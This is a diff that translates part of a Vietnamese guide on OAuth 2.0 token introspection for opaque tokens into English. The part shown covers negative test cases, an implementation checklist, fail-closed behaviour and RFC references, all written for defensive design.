-| **Token hết hạn** | exp đã qua. | RS từ chối. |
-| **Token trước nbf** | Không thỏa thời điểm bắt đầu. | RS từ chối. |
-| **Token bị sửa** | Thay một ký tự opaque token. | Không xác minh được. |
-| **Thiếu token field** | Form POST không có token. | AS từ chối request không hợp lệ. |
-| **Hai token fields** | Form có hai token values. | Strict parser từ chối mơ hồ. |
-| **token_type_hint giả** | Hint access_token cho credential khác loại. | AS không tin hint làm bằng chứng. |
-| **RS credential sai** | Secret/certificate không hợp lệ. | AS từ chối introspection caller. |
-| **RS không được xem token** | Payments RS hỏi token dành riêng Orders. | AS hạn chế/ẩn metadata, không lộ PII. |
-| **active=false** | AS trả inactive. | RS không tạo principal. |
-| **active là string** | Response có active="true". | RS từ chối schema. |
-| **active thiếu** | Response không có field active. | RS fail closed. |
-| **Response malformed** | JSON lỗi cú pháp hoặc quá lớn. | RS không chấp nhận. |
-| **aud sai** | AT Orders gửi Payments. | Payments từ chối. |
-| **aud prefix** | aud=orders-api-backup cho Orders. | Từ chối so khớp gần giống. |
-| **aud thiếu** | Profile RS yêu cầu aud nhưng response thiếu. | RS từ chối. |
-| **multi-aud ngoài policy** | Token nhiều recipients khi policy single-aud. | RS từ chối. |
-| **Scope thiếu** | AT chỉ orders:read, endpoint yêu cầu orders:approve. | RS từ chối authorization. |
-| **Service token tại user endpoint** | Client credentials AT gọi endpoint user-only. | RS từ chối principal type. |
-| **Refresh token làm AT** | AS nhận diện RT active. | RS không nhận thay access token. |
-| **ID token làm AT** | OIDC ID token đưa vào API. | RS từ chối type/aud. |
-| **Wrong issuer** | Metadata issuer không được tin. | RS từ chối. |
-| **HTTP 401 introspection** | Caller RS auth thất bại. | Fail closed, cảnh báo cấu hình. |
-| **HTTP 503 introspection** | AS unavailable. | Không allow mặc định. |
-| **Timeout/TLS lỗi** | Không xác minh được AS. | Fail closed. |
-| **Cache quá exp** | Cached true nhưng token đã hết hạn. | RS từ chối. |
-| **Cache sau revoke** | Revoke trong cache TTL. | Hành vi đúng SLA revocation, có đo lag. |
-| **Cache nhầm RS** | Payments dùng cached metadata của Orders. | Không vượt qua audience. |
-| **Concurrent calls** | Nhiều request cùng token. | Single-flight/cache không lẫn context. |
-| **Cross-tenant** | Token đúng aud/scope, order tenant không được phép. | RS từ chối. |
-| **Sender proof sai** | DPoP/mTLS proof không đúng binding. | RS từ chối. |
-| **Endpoint do client chọn** | Client gửi introspection URL ngoài allowlist. | RS không gửi token ra ngoài. |
-| **Multi-AS probing** | RS gửi cùng token đến mọi AS. | Kiến trúc/test chặn disclosure sai. |
-| **Gateway header giả** | Client tự gửi X-Token-Active=true. | Không ảnh hưởng kết quả xác minh. |
+| **Valid active** | Unexpired Orders opaque AT, valid `aud`/`scope`. | RS proceeds to check business permissions. |
+| **Nonexistent token** | Send random token. | AS returns `active=false`, RS rejects. |
+| **Revoked token** | Token was revoked. | `active=false` after state update per policy. |
+| **Expired token** | `exp` has passed. | RS rejects. |
+| **Token before `nbf`** | Start time not yet reached. | RS rejects. |
+| **Tampered token** | Change one character of the opaque token. | Cannot verify. |
+| **Missing token field** | Form POST without `token`. | AS rejects invalid request. |
+| **Duplicate token fields** | Form has two `token` values. | Strict parser rejects ambiguity. |
+| **Fake `token_type_hint`** | Hint `access_token` for another credential type. | AS does not trust hint as proof. |
+| **Invalid RS credential** | Invalid secret/certificate. | AS rejects introspection caller. |
+| **RS unauthorized for token** | Payments RS queries an Orders-only token. | AS restricts/hides metadata, no PII leaked. |
+| **`active=false`** | AS returns inactive. | RS does not create principal. |
+| **`active` as string** | Response has `active="true"`. | RS rejects schema. |
+| **Missing `active`** | Response lacks `active` field. | RS fails closed. |
+| **Malformed response** | Syntax-broken or oversized JSON. | RS rejects. |
+| **Wrong `aud`** | Orders AT sent to Payments. | Payments rejects. |
+| **`aud` prefix** | `aud=orders-api-backup` sent to Orders. | Reject near-match. |
+| **Missing `aud`** | RS profile requires `aud` but response omits it. | RS rejects. |
+| **Disallowed multi-aud** | Multi-recipient token under single-aud policy. | RS rejects. |
+| **Missing scope** | AT only has `orders:read`, endpoint requires `orders:approve`. | RS denies authorization. |
+| **Service token on user endpoint** | Client-credentials AT calls user-only endpoint. | RS rejects principal type. |
+| **Refresh token as AT** | AS recognizes RT as active. | RS does not accept it as an access token. |
+| **ID token as AT** | OIDC ID token presented to API. | RS rejects type/aud. |
+| **Wrong issuer** | Untrusted metadata issuer. | RS rejects. |
+| **HTTP 401 introspection** | RS caller auth fails. | Fail closed, alert configuration. |
+| **HTTP 503 introspection** | AS unavailable. | Do not allow by default. |
+| **Timeout/TLS error** | Cannot verify AS. | Fail closed. |
+| **Cached past `exp`** | Cached `true` but token has expired. | RS rejects. |
+| **Cached after revoke** | Revoked during cache TTL. | Behavior meets revocation SLA, lag measured. |
+| **Wrong-RS cache** | Payments uses Orders' cached metadata. | Fails audience check. |
+| **Concurrent calls** | Multiple requests with same token. | Single-flight/cache does not mix contexts. |
+| **Cross-tenant** | Token has valid `aud`/`scope`, order belongs to disallowed tenant. | RS rejects. |
+| **Invalid sender proof** | DPoP/mTLS proof does not match binding. | RS rejects. |
+| **Client-chosen endpoint** | Client sends introspection URL outside allowlist. | RS does not send token externally. |
+| **Multi-AS probing** | RS sends same token to every AS. | Architecture/test prevents improper disclosure. |
+| **Spoofed gateway header** | Client sends `X-Token-Active=true`. | Does not affect verification result. |
 
-### Bộ test tối thiểu qua hai API
+### Minimal Cross-API Test Suite
 
 ~~~text
 OpaqueOrders:
@@ -1098,45 +1098,45 @@ D. Orders + revoked token     -> DENY after allowed cache window
 E. Orders + introspection 503 -> FAIL CLOSED
 ~~~
 
-**check business authorization** không đồng nghĩa chắc chắn HTTP 200; còn quyền tenant và trạng thái Order.
+**"check business authorization"** does not guarantee HTTP 200; tenant permissions and Order state still apply.
 
-## 27. Checklist triển khai và vận hành
+## 27. Implementation and Operations Checklist
 
-1. **Token profile:** RS chỉ nhận opaque access token đúng contract, không nhận RT/ID token thay AT?
-2. **Trusted endpoint:** Introspection URI từ issuer metadata/configuration được tin cậy, không từ client?
-3. **HTTPS/TLS:** Kết nối RS–AS được bảo vệ, xác minh certificate/hostname, không downgrade?
-4. **RS authentication:** AS xác thực caller và giới hạn RS nào được truy vấn token?
-5. **Disclosure policy:** AS chỉ trả metadata cần thiết; inactive token không lộ thông tin riêng?
-6. **Request:** POST form, một trường token, token_type_hint chỉ dùng làm hint?
-7. **No URL tokens:** Không đưa raw token vào query string hoặc logs?
-8. **Response schema:** RS yêu cầu active là boolean và xử lý malformed response fail closed?
-9. **Active=false:** Không tạo principal, không thực hiện API action?
-10. **Token type:** RS chỉ chấp nhận access token đúng profile/transport?
-11. **Issuer:** RS kiểm đúng AS tin cậy; không dò nhiều AS bằng cùng Bearer token?
-12. **Audience:** RS kiểm exact identifier của mình hoặc cơ chế recipient binding được đánh giá?
-13. **Scope:** RS parse exact scope và kiểm theo endpoint/method?
-14. **Principal:** RS phân biệt End-User và service principal của client_credentials?
-15. **Tenant:** RS kiểm quyền theo tài nguyên thực, không chỉ tin header/path?
-16. **Time:** RS kiểm exp/nbf theo policy và không giữ cache quá token expiry?
-17. **Revocation:** Cache TTL/invalidation đáp ứng SLA an toàn, kể cả khi client bị khóa?
-18. **AS outage:** 401 caller auth, 5xx, timeout, TLS error không tạo đường bypass?
-19. **Cache key:** Có token identity, issuer, RS caller/disclosure context, chính sách eviction?
-20. **Rate limiting:** Có giới hạn introspection tải lớn và token enumeration?
-21. **Sender binding:** Nếu DPoP/mTLS, có kiểm proof từ request hiện tại với token binding?
-22. **Gateway:** Không tin headers do client giả và không cho bypass introspection?
-23. **SSRF:** Không dùng URI AS/introspection do client chỉ định?
-24. **Observability:** Có metrics inactive/mismatch/latency/cache/revoke lag mà không log token?
-25. **Negative tests:** Bao phủ inactive, bad caller, sai type/aud/scope, AS outage, cache, tenant, sender proof?
+1. **Token profile:** Does the RS accept only opaque access tokens matching the contract, rejecting RT/ID tokens as ATs?
+2. **Trusted endpoint:** Is the introspection URI obtained from trusted issuer metadata/configuration, not from the client?
+3. **HTTPS/TLS:** Is the RS–AS connection protected with certificate/hostname validation and no downgrade?
+4. **RS authentication:** Does the AS authenticate the caller and restrict which RS may query which tokens?
+5. **Disclosure policy:** Does the AS return only needed metadata and reveal no private info for inactive tokens?
+6. **Request:** Form POST, single `token` field, `token_type_hint` used only as a hint?
+7. **No URL tokens:** Are raw tokens kept out of query strings and logs?
+8. **Response schema:** Does the RS require `active` as a boolean and fail closed on malformed responses?
+9. **`active=false`:** No principal created, no API action executed?
+10. **Token type:** Does the RS accept only access tokens matching profile/transport?
+11. **Issuer:** Does the RS check the expected trusted AS without probing multiple AS instances with the same Bearer token?
+12. **Audience:** Does the RS check its exact identifier or an evaluated recipient-binding mechanism?
+13. **Scope:** Does the RS parse exact scopes and enforce them per endpoint/method?
+14. **Principal:** Does the RS distinguish End-User from `client_credentials` service principals?
+15. **Tenant:** Does the RS enforce permissions on the actual resource rather than trusting headers/paths?
+16. **Time:** Does the RS enforce `exp`/`nbf` per policy and never cache past token expiry?
+17. **Revocation:** Do cache TTLs/invalidation meet security SLAs, including when a client is disabled?
+18. **AS outage:** Do 401 caller auth, 5xx, timeouts, and TLS errors have no bypass paths?
+19. **Cache key:** Does it include token identity, issuer, RS caller/disclosure context, and eviction policies?
+20. **Rate limiting:** Are introspection load spikes and token enumeration throttled?
+21. **Sender binding:** For DPoP/mTLS, is proof verified on the current request against token binding?
+22. **Gateway:** Are spoofed client headers untrusted and introspection bypasses blocked?
+23. **SSRF:** Are client-supplied AS/introspection URIs rejected?
+24. **Observability:** Are inactive/mismatch/latency/cache/revoke-lag metrics collected without logging tokens?
+25. **Negative tests:** Do tests cover inactive, bad caller, wrong type/aud/scope, AS outage, cache, tenant, and sender proof?
 
-## Kết luận
+## Conclusion
 
-**Introspection endpoint cho opaque token** là giao thức để Resource Server được ủy quyền hỏi Authorization Server về **trạng thái và metadata** của một token mà RS không thể tự giải mã đáng tin. Theo **RFC 7662**, RS gửi token qua **POST với TLS và caller authentication**, nhận JSON có **active** cùng những thông tin tùy chọn được AS cho phép tiết lộ.
+The **introspection endpoint for opaque tokens** is the protocol allowing an authorized Resource Server to ask the Authorization Server about the **status and metadata** of a token the RS cannot reliably decode itself. Under **RFC 7662**, the RS sends the token via **POST over TLS with caller authentication**, receiving JSON containing **active** and optional fields the AS permits to be disclosed.
 
-**Điểm mấu chốt: active=true chưa phải authorization.** Resource Server vẫn phải kiểm **token type, issuer, audience, thời hạn, scope, principal, sender proof (nếu áp dụng) và quyền trên tài nguyên/tenant**. Token inactive, metadata sai hoặc không xác minh được vì lỗi AS đều phải **không được cho qua**.
+**Key takeaway: `active=true` is not authorization.** The Resource Server must still verify **token type, issuer, audience, lifetime, scope, principal, sender proof (if applicable), and resource/tenant permissions**. Inactive tokens, mismatched metadata, or unverifiable tokens due to AS errors must all be **blocked**.
 
-Introspection giúp quản lý trạng thái tập trung và hỗ trợ thu hồi token, nhưng **cache, độ trễ mạng, khả năng sẵn sàng của AS, bảo mật introspection credentials và phân quyền metadata** là các phần quan trọng của thiết kế. Một triển khai tốt không chỉ có endpoint trả active mà còn có **trust boundary rõ, fail-closed behavior, kiểm thử âm tính và SLA revocation có thể đo được**.
+Introspection enables centralized state management and supports token revocation, but **caching, network latency, AS availability, introspection credential security, and metadata authorization** are critical parts of the design. A sound implementation does not merely have an endpoint returning active—it enforces **clear trust boundaries, fail-closed behavior, negative testing, and measurable revocation SLAs**.
 
-### Tài liệu tham khảo
+### References
 
 - [RFC 7662 — OAuth 2.0 Token Introspection](https://www.rfc-editor.org/rfc/rfc7662)
 - [RFC 7662 — Section 2.1: Introspection Request](https://www.rfc-editor.org/rfc/rfc7662#section-2.1)
@@ -1155,6 +1155,3 @@ Introspection giúp quản lý trạng thái tập trung và hỗ trợ thu hồ
 - [RFC 9449 — Demonstrating Proof of Possession (DPoP)](https://www.rfc-editor.org/rfc/rfc9449)
 - [RFC 9700 — Best Current Practice for OAuth 2.0 Security](https://www.rfc-editor.org/rfc/rfc9700)
 - [OWASP OAuth 2.0 Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/OAuth2_Cheat_Sheet.html)
-
-
-
